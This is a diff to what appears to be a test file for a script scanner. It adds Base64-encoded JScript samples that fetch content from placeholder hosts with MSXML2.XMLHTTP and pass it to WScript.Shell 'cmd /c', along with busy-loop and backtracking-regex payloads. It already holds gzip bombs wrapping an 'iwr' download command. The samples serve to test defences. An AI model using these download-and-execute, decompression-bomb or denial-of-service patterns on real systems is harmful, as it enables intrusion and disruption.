@@ -200,6 +200,9 @@ const CMD = {
 const X = 'x'.repeat(1000000);
 let bombB64 = null;
 const bomb16 = () => bombB64 || (bombB64 = b64(zlib.gzipSync(Buffer.concat([Buffer.from('iwr http://x.example.invalid/a '), Buffer.alloc(16 * 1024 * 1024 - 64, 97)]))));
+const manyScripts = (n, body, passes) => Array.from({ length: n }, (_, i) => 'var s' + i + ' = "' + b64(Buffer.from(
+  'var x = new ActiveXObject("MSXML2.XMLHTTP"); x.open("GET", "http://h' + i + '.example/", false); x.send(); var t = x.responseText; var big = new Array(1 << 18).join("a");\n'
+  + 'for (var k = 0; k < ' + (passes || 400) + '; k++) t.split("").map(function (c) { ' + body + ' });\nnew ActiveXObject("WScript.Shell").Run("cmd /c echo " + t);')) + '";').join('\n');
 const SCAN = {
   'a megabyte variable, 300 references a line, 60 lines': { tag: 'bat', src: () => '@echo off\nset a=' + X + '\n' + ('echo ' + '%a%'.repeat(300) + '\n').repeat(60) },
   'a megabyte variable, three references a line, 1 000 lines': { tag: 'bat', src: () => '@echo off\nset a=' + X + '\n' + 'echo %a%%a%%a%\n'.repeat(1000) + 'echo %comspec:~0,1%\n' },
@@ -214,6 +217,14 @@ const SCAN = {
   'Get-Command with sixty stars': { tag: 'ps1', src: () => '&(gcm i' + '*'.repeat(62) + 'q) x' },
   'bash slices of a long value, 500 a line': { tag: 'bash', src: () => "a='" + 'curl '.repeat(60) + "'\n" + Array.from({ length: 60 }, () => 'echo ' + '${a:0:300}'.repeat(500)).join('\n') },
   'forty-five gzip bombs in Base64': { tag: 'ps1', src: () => Array.from({ length: 45 }, (_, i) => '$z' + i + " = '" + bomb16() + "'").join('\n') },
+  // Many scripts in one file, each decoded from Base64 and evaluated in
+  // turn, each with a second evaluation (the host model's) that spends
+  // whatever it is given: callbacks asked what they give, each to the
+  // end of its steps; the same with a callback that is slow. The
+  // allowance of the second evaluations is the file's, not a script's
+  // (ScriptEval `startModel`).
+  'sixteen scripts in Base64, each second evaluation spending its steps': { tag: 'js', src: () => manyScripts(16, 'var n = 0; while (n < 100000) n++; return c.charCodeAt(0);') },
+  'sixteen scripts in Base64, each second evaluation spending its time': { tag: 'js', src: () => manyScripts(16, 'return (big + "b").replace(/a/g, "c").length + /(a|aa)+$/.test(big.slice(0, 30) + "b");', 2000) },
 };
 
 // JavaScript the evaluator now reads whatever the file is tagged (the
